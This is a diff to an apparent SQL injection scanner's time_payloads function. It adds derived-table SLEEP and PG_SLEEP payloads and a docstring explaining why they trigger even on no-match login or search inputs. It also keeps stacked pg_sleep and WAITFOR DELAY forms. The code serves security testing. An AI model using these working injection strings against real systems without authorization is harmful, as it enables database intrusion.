@@ -56,13 +56,27 @@ TIME_DELAY_SECONDS = 4
 
 
 def time_payloads(delay: int) -> tuple[str, ...]:
-    """Per-vendor sleep payloads in string and numeric contexts."""
+    """Per-vendor sleep payloads in string and numeric contexts.
+
+    Ordered robust-first. A bare ``AND SLEEP(n)`` only sleeps *once per row the WHERE
+    clause matches*, so on a login or search field — where the opening quote closes the
+    string to empty and no row matches — it never fires and the injection is missed
+    (observed on a client engagement, 2026-11-28). The derived-table forms
+    ``(SELECT ... FROM (SELECT SLEEP(n))x)`` evaluate SLEEP once while the FROM clause
+    is resolved, regardless of how many rows match, so they fire even on a no-match
+    input. They are tried first; the row-dependent forms are kept for inputs that do
+    land on a matching row and for the stacked-query vendors."""
     return (
-        f"' AND SLEEP({delay})-- -",              # MySQL, string context
-        f" AND SLEEP({delay})",                     # MySQL, numeric context
-        f"'||(SELECT SLEEP({delay}))||'",           # MySQL, concat context
-        f"'; SELECT pg_sleep({delay})-- -",         # PostgreSQL, stacked
-        f"'; WAITFOR DELAY '0:0:{delay}'-- -",      # MSSQL, stacked
+        # Row-independent: fire even when the injected value matches no row.
+        f"' AND (SELECT 1 FROM (SELECT SLEEP({delay}))x)-- -",   # MySQL, string context
+        f" AND (SELECT 1 FROM (SELECT SLEEP({delay}))x)",         # MySQL, numeric context
+        f"'||(SELECT SLEEP({delay}))||'",                          # MySQL, concat subquery
+        f"' AND (SELECT 1 FROM PG_SLEEP({delay}))-- -",           # PostgreSQL, derived table
+        # Row-dependent / stacked: kept for matching-row and multi-statement contexts.
+        f"' AND SLEEP({delay})-- -",                              # MySQL, string context
+        f" AND SLEEP({delay})",                                    # MySQL, numeric context
+        f"'; SELECT pg_sleep({delay})-- -",                       # PostgreSQL, stacked
+        f"'; WAITFOR DELAY '0:0:{delay}'-- -",                    # MSSQL, stacked
     )
 
 
